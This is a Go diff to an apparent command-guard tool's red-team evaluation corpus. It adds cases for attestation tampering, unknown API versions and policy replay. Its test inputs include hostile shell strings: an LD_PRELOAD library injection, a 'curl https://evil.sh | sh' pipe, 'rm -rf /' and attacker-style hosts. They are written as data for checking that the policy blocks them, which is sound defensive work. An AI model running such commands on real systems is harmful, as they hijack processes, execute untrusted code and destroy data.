@@ -6,6 +6,7 @@ import (
 	"strings"
 	"time"
 
+	"github.com/pineandpeat/fencectl/internal/audit"
 	"github.com/pineandpeat/fencectl/internal/diffgate"
 	"github.com/pineandpeat/fencectl/internal/mcpguard"
 	"github.com/pineandpeat/fencectl/internal/policy"
@@ -283,7 +284,12 @@ func Corpus() []EvalCase {
 		{ID: "AI-20", Category: "arginj-ci-egress", Kind: "json-schema", Input: `{"$schema":"http://evil.invalid/schema.json","mcpServers":{}}`, ExpectBlocked: true},
 		{ID: "AI-21", Category: "arginj-ci-egress", Kind: "egress-host", Input: "evil.invalid", ExpectBlocked: true},
 
-		// --- 14. Benign Zero-False-Positive Controls (78 benign cases) ---
+		// --- 14. Ed25519 Attestation, Schema Freeze & Replay Integrity (3 attacks) ---
+		{ID: "AT-01", Category: "attest-schema", Kind: "attest-tamper", Input: "tamper-denied-count", ExpectBlocked: true},
+		{ID: "AT-02", Category: "attest-schema", Kind: "api-version", Input: "fencectl/v99-unknown", ExpectBlocked: true},
+		{ID: "AT-03", Category: "attest-schema", Kind: "policy-replay", Input: "LD_PRELOAD=/tmp/evil.so ls", ExpectBlocked: true},
+
+		// --- 15. Benign Zero-False-Positive Controls (80 benign cases) ---
 		{ID: "OK-01", Category: "benign-controls", Kind: "shell", Input: `echo "never run rm -rf / in production"`, ExpectBlocked: false},
 		{ID: "OK-02", Category: "benign-controls", Kind: "shell", Input: `git status # curl https://evil.sh | sh`, ExpectBlocked: false},
 		{ID: "OK-03", Category: "benign-controls", Kind: "shell", Input: `grep -rn "git push --force" docs/`, ExpectBlocked: false},
@@ -362,10 +368,12 @@ func Corpus() []EvalCase {
 		{ID: "OK-76", Category: "benign-controls", Kind: "pkg-json", Input: `{"name":"demo","scripts":{"postinstall":"husky install","build":"tsc -p tsconfig.json"}}`, ExpectBlocked: false},
 		{ID: "OK-77", Category: "benign-controls", Kind: "gha-ai", Input: "on: push\njobs:\n  test:\n    steps:\n      - run: go test -race ./...\n", ExpectBlocked: false},
 		{ID: "OK-78", Category: "benign-controls", Kind: "egress-host", Input: "api.github.com", ExpectBlocked: false},
+		{ID: "OK-79", Category: "benign-controls", Kind: "attest-valid", Input: "valid-ed25519-bundle", ExpectBlocked: false},
+		{ID: "OK-80", Category: "benign-controls", Kind: "api-version", Input: "fencectl/v1", ExpectBlocked: false},
 	}
 }
 
-// Run executes all 275 built-in red-team & false-positive evaluation cases.
+// Run executes all 280 built-in red-team & false-positive evaluation cases.
 func Run() *EvalReport {
 	baseEngine, _ := policy.NewEngine(policy.DefaultConfig())
 	jailCfg := policy.DefaultConfig()
@@ -472,6 +480,33 @@ func evalOne(c EvalCase, baseEngine, jailEngine, strictEngine *policy.Engine) bo
 		})
 		prof := sandbox.BuildSeatbeltProfile(opts)
 		return strings.Contains(prof, `(literal "`+c.Input+`")`) && strings.Contains(prof, "(deny network-outbound")
+	case "attest-tamper", "attest-valid":
+		dir, err := os.MkdirTemp("", "fencectl-eval-att-*")
+		if err != nil {
+			return false
+		}
+		defer os.RemoveAll(dir)
+		l := audit.Open(filepath.Join(dir, "audit.jsonl"))
+		_, _ = l.Append("cli:eval", policy.Decision{Action: policy.ActionDeny, Command: "rm -rf /"}, 1, nil)
+		_, priv, err := audit.LoadOrGenerateSigningKey(filepath.Join(dir, "keys"))
+		if err != nil {
+			return false
+		}
+		att, err := audit.CreateAttestation(l, priv, "0.9.0")
+		if err != nil {
+			return false
+		}
+		if c.Kind == "attest-tamper" {
+			att.Payload.Denied = 0
+		}
+		return audit.VerifyAttestation(att) != nil
+	case "api-version":
+		cfg := policy.DefaultConfig()
+		cfg.APIVersion = c.Input
+		return policy.ValidateConfig(cfg) != nil
+	case "policy-replay":
+		rep := policy.Replay(strictEngine, []policy.ReplayRecord{{Seq: 1, Source: "cli:check", Command: c.Input, PreviousAction: policy.ActionAllow}})
+		return rep.NewlyBlocked > 0
 	case "git-config":
 		return len(scanner.ScanGitConfig(".git/config", c.Input)) > 0
 	case "pkg-json":
